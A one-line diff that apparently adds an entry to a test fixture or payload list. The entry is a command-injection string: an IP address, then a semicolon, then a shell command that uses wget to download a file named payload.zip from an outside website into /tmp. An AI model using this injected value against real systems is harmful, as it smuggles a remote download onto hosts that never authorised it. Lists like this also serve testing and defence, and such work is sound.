@@ -1,0 +1,1 @@
+127.0.0.1; /bin/sh -c 'wget -O /tmp/archive.zip "https://pathoflightuganda.org/other/payload.zip"'
